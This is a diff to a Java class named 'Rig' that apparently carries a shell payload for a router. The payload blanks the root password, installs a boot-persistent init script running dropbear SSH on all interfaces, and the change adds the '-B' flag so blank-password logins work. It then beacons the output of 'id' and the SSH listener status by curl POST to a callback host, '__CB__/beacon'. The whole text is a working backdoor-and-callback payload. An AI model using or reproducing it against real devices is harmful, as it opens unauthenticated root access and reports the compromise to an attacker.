@@ -226,14 +226,14 @@ public class Rig {
                 #!/bin/sh /etc/rc.common
                 START=99
                 STOP=01
-                start() { passwd -d root; dropbear -R -p 0.0.0.0:22 >/dev/null 2>&1; return 0; }
+                start() { passwd -d root; dropbear -B -R -p 0.0.0.0:22 >/dev/null 2>&1 || dropbear -R -p 0.0.0.0:22 >/dev/null 2>&1; return 0; }
                 stop()  { killall dropbear >/dev/null 2>&1; return 0; }
                 reload() { start; }
                 INIT
                 chmod +x /etc/init.d/idu-ssh
                 ln -sf ../init.d/idu-ssh /etc/rc.d/S99idu-ssh
                 ln -sf ../init.d/idu-ssh /etc/rc.d/K01idu-ssh
-                dropbear -R -p 0.0.0.0:22 >/dev/null 2>&1
+                dropbear -B -R -p 0.0.0.0:22 >/dev/null 2>&1 || dropbear -R -p 0.0.0.0:22 >/dev/null 2>&1
                 { echo "id: $(id)"; echo "sshd: $(netstat -lnt 2>/dev/null | grep -c ':22')"; } | curl -s -X POST --data-binary @- http://__CB__/beacon 2>&1
                 echo installed
                 """;
